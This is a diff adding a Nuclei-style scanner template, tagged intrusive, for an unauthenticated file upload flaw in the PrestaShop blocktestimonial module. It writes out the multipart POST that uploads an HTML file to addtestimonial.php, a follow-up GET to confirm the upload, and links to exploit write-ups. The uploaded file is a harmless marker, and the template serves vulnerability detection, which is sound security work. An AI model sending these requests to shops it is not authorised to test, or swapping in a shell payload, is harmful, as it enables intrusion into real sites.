@@ -1,0 +1,93 @@
+id: prestashop-blocktestimonial-file-upload
+name: Prestashop Blocktestimonial Modules - File Upload Vulnerability
+author: MaStErChO
+severity: critical
+tags:
+- intrusive
+- file-upload
+- blocktestimonial
+- prestashop
+- vuln
+- nuclei
+references:
+- https://3xploit7.blogspot.com/2016/12/pretashop-blocktestimonial-upload-shell.html
+- https://github.com/indoxploit-coders/blocktestimonial-file-upload
+- https://exploit.linuxsec.org/prestashop-module-blocktestimonial-file-upload-auto-exploit
+info:
+  cwe-id: CWE-434
+  imported-from: nuclei
+variables:
+  filename: wm43LAG
+  data: a51Tj2
+requests:
+- raw:
+  - 'POST /modules/blocktestimonial/addtestimonial.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryLSo7Btb6nGcpR9Cl
+
+
+    ------WebKitFormBoundaryLSo7Btb6nGcpR9Cl
+
+    Content-Disposition: form-data; name="testimonial_submitter_name"
+
+
+    a51Tj2
+
+    ------WebKitFormBoundaryLSo7Btb6nGcpR9Cl
+
+    Content-Disposition: form-data; name="testimonial_title"
+
+
+    a51Tj2
+
+    ------WebKitFormBoundaryLSo7Btb6nGcpR9Cl
+
+    Content-Disposition: form-data; name="testimonial_main_message"
+
+
+    a51Tj2
+
+    ------WebKitFormBoundaryLSo7Btb6nGcpR9Cl
+
+    Content-Disposition: form-data; name="testimonial_img"; filename="wm43LAG.html"
+
+    Content-Type: text/html
+
+
+    <html>
+
+    <body>
+
+    <h1>a51Tj2</h1>
+
+    </body>
+
+    </html>
+
+
+    ------WebKitFormBoundaryLSo7Btb6nGcpR9Cl
+
+    Content-Disposition: form-data; name="testimonial"
+
+
+    Submit Testimonial
+
+    ------WebKitFormBoundaryLSo7Btb6nGcpR9Cl--'
+  - 'GET /upload/wm43LAG.html HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: true
+  max-redirects: 3
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_1, "Your testimonial was submitted successfully.")
+  - type: dsl
+    dsl:
+    - contains(body_2, "a51Tj2")
